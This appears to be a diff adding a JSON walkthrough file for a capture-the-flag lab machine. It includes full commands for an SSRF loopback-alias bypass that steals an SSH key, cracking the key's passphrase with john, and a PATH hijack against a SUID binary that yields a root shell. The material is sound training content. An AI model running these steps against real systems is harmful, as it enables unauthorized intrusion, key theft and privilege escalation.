@@ -1,0 +1,93 @@
+{
+  "tools": [
+    {
+      "name": "nmap",
+      "use": "port + service scan",
+      "cmd": "nmap -sT -sVC -p- TARGET"
+    },
+    {
+      "name": "curl",
+      "use": "SSRF past the filter to the internal agent",
+      "cmd": "curl -s -X POST http://TARGET/ --data-urlencode 'url=http://127.1:9000/files/deploy_key'"
+    },
+    {
+      "name": "ssh2john",
+      "use": "convert the encrypted key to a crackable hash",
+      "cmd": "ssh2john deploy_key > k.hash"
+    },
+    {
+      "name": "john",
+      "use": "crack the key passphrase",
+      "cmd": "john --wordlist=/usr/share/wordlists/rockyou.txt k.hash"
+    },
+    {
+      "name": "ssh",
+      "use": "log in with the key + passphrase",
+      "cmd": "ssh -i deploy_key deploy@TARGET"
+    },
+    {
+      "name": "find",
+      "use": "locate the SUID binary to PATH-hijack",
+      "cmd": "find / -perm -4000 -type f 2>/dev/null"
+    }
+  ],
+  "objectives": [
+    "Bypass an SSRF host filter to reach an internal service.",
+    "Steal and crack an encrypted SSH private key.",
+    "Escalate by hijacking PATH against a SUID binary."
+  ],
+  "concepts": [
+    {
+      "term": "SSRF",
+      "explain": "The server fetches a URL you control, reaching internal services you cannot."
+    },
+    {
+      "term": "Loopback aliases",
+      "explain": "127.1, decimal and octal forms all resolve to 127.0.0.1, bypassing text filters."
+    },
+    {
+      "term": "PATH hijack",
+      "explain": "A root program calling a command by name runs your look-alike if it comes first in PATH."
+    }
+  ],
+  "hints": [
+    {
+      "title": "Understand the filter",
+      "text": "The preview fetches external URLs but blocks internal ones by comparing the hostname text against a list (`localhost`, `127.0.0.1`, ...). It never resolves the name first."
+    },
+    {
+      "title": "Bypass",
+      "text": "Use a different string that still resolves to loopback: `http://127.1:9000/`. The internal deploy agent on port 9000 serves an SSH key at `/files/deploy_key`."
+    },
+    {
+      "title": "Use the key",
+      "text": "The key is encrypted. Crack the passphrase: `ssh2john deploy_key > k.hash; john --wordlist=rockyou.txt k.hash`. Then SSH as `deploy`."
+    },
+    {
+      "title": "Root it",
+      "text": "Find SUID binaries. `vault-backup` runs `tar` without a full path, as root. Put a malicious `tar` first in PATH and run it."
+    }
+  ],
+  "walkthrough": [
+    {
+      "title": "Find the SSRF",
+      "body": "Port 80 hosts a link-preview form. It rejects `http://127.0.0.1:9000/` as internal."
+    },
+    {
+      "title": "Bypass & steal the key",
+      "body": "```\ncurl -s -X POST http://10.13.37.16/ --data-urlencode 'url=http://127.1:9000/files/deploy_key'\n```\nReturns an encrypted RSA private key. Save it as `deploy_key`."
+    },
+    {
+      "title": "Crack the passphrase",
+      "body": "```\nchmod 600 deploy_key\nssh2john deploy_key > k.hash\njohn --wordlist=/usr/share/wordlists/rockyou.txt k.hash\n```\nPassphrase is `liverpool`."
+    },
+    {
+      "title": "Foothold",
+      "body": "```\nssh -i deploy_key deploy@10.13.37.16      # passphrase: liverpool\ncat ~/user.txt\n```"
+    },
+    {
+      "title": "Privilege escalation (PATH hijack)",
+      "body": "```\nfind / -perm -4000 -type f 2>/dev/null     # /usr/local/bin/vault-backup\nstrings /usr/local/bin/vault-backup | grep tar   # calls 'tar' by name as root\ncd /tmp\nprintf '#!/bin/sh\\ncp /bin/bash /tmp/rb; chmod 4755 /tmp/rb\\n' > tar\nchmod +x tar\nPATH=/tmp:$PATH /usr/local/bin/vault-backup\n/tmp/rb -p\ncat /root/root.txt\n```"
+    }
+  ]
+}
